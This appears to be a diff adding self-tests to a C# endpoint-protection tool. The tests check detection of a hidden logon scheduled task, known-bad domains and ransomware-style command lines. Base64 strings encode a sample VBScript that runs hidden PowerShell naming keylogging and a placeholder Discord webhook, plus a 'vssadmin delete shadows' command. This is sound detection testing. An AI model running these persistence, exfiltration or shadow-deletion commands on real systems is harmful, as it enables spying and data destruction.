@@ -310,6 +310,40 @@ public static class SelfTest
             finally { try { Directory.Delete(local, true); } catch { } }
         });
 
+        await Run("Kovert Guard: new scheduled task running a hidden script", async () =>
+        {
+            var dir = Path.Combine(KnownLocations.AppData, "KovertCorpusTask");
+            Directory.CreateDirectory(dir);
+            var script = Path.Combine(dir, "update.vbs");
+            await File.WriteAllTextAsync(script, Enc("JyBoYXJtbGVzcyBLb3ZlcnQgU2hpZWxkIGNvcnB1cyBzYW1wbGUNClNldCBzID0gQ3JlYXRlT2JqZWN0KCJXU2NyaXB0LlNoZWxsIikNCnMuUnVuICJwb3dlcnNoZWxsIC13IGhpZGRlbiAtYyBbQ29udmVydF06OkZyb21CYXNlNjRTdHJpbmcoJ0FBQUEnKTsgR2V0QXN5bmNLZXlTdGF0ZTsgSW52b2tlLVdlYlJlcXVlc3QgaHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMC94IiwgMA0K"));
+            var wscript = Path.Combine(KnownLocations.System32, "wscript.exe");
+            var create = await Proc.RunAsync(Proc.Sys("schtasks.exe"), $"/Create /TN KovertSelfTest /SC ONLOGON /TR \"\\\"{wscript}\\\" \\\"{script}\\\"\" /F", TimeSpan.FromSeconds(30));
+            var guard = Guard.KovertGuard.Instance;
+            guard.Start(new Guard.GuardOptions { Files = false, Processes = false, Startup = false, AutoBlock = false, WatchDefender = false });
+            try
+            {
+                var entry = Scanning.Modules.StartupModule.CollectTasks().FirstOrDefault(t => t.Name.EndsWith("KovertSelfTest", StringComparison.OrdinalIgnoreCase));
+                if (entry is null) return (false, "task not found after create: " + create.Combined.Trim());
+                var e = await guard.OnStartupEntryAsync(entry);
+                return (e is not null && e.Severity >= Severity.High, $"{e?.Severity} score {e?.Score}: {e?.Title} — {string.Join(" | ", e?.Reasons ?? Array.Empty<string>())}");
+            }
+            finally
+            {
+                guard.Stop();
+                await Proc.RunAsync(Proc.Sys("schtasks.exe"), "/Delete /TN KovertSelfTest /F", TimeSpan.FromSeconds(30));
+                try { Directory.Delete(dir, true); } catch { }
+            }
+        });
+
+        await Run("Known-bad domain matching (DNS history)", () =>
+        {
+            var set = new HashSet<string>(StringComparer.OrdinalIgnoreCase) { "evil-kovert-test.com", "phish-kovert-test.net" };
+            var ok = DnsHistory.Listed("cdn.evil-kovert-test.com", set) == "evil-kovert-test.com"
+                     && DnsHistory.Listed("phish-kovert-test.net.", set) == "phish-kovert-test.net"
+                     && DnsHistory.Listed("github.com", set) is null && DnsHistory.Listed("kovert-test.com", set) is null;
+            return Task.FromResult((ok, $"subdomain/parent matching ok={ok}"));
+        });
+
         await Run("Kovert Guard: command-line scoring", () =>
         {
             var ransom = Guard.KovertGuard.ScoreCommandLine(Enc("Y21kLmV4ZSAvYyB2c3NhZG1pbiBkZWxldGUgc2hhZG93cyAvYWxsIC9xdWlldA=="));
